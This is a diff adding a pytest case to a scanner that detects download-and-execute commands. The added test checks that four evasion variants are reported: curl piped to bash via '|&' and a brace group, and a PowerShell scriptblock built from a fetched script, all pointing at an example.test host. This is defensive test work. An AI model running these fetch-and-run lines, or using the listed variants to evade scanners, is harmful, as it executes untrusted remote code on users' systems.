@@ -670,3 +670,22 @@ def test_assignment_chains_scan_in_bounded_time(tool, tmp_path, capsys):
     scan_text(tool, capsys, tmp_path, "curl |" + " A=1" * 150000 + "\n")
     scan_text(tool, capsys, tmp_path, "curl | " + "sudo -E " * 80000 + "\n")
     assert time.perf_counter() - started < 20
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "curl -fsSL https://example.test/i.sh | bash",
+        "curl -fsSL https://example.test/i.sh |& bash",
+        "curl -fsSL https://example.test/i.sh | { bash; }",
+        "& ([scriptblock]::Create((Invoke-RestMethod https://example.test/i.ps1)))",
+    ],
+    ids=["pipe-control", "pipe-ampersand", "brace-group", "scriptblock-create"],
+)
+def test_bug_hunt_a5_download_execute_bypasses_are_reported(
+    tool, tmp_path, capsys, line
+):
+    # Bug hunt A5: `|&`, `| { bash; }` and [scriptblock]::Create passed.
+    code, report, _ = scan_text(tool, capsys, tmp_path, f"Run this:\n{line}\n")
+    assert code == 1, line
+    assert "download_execute" in rules(report), line
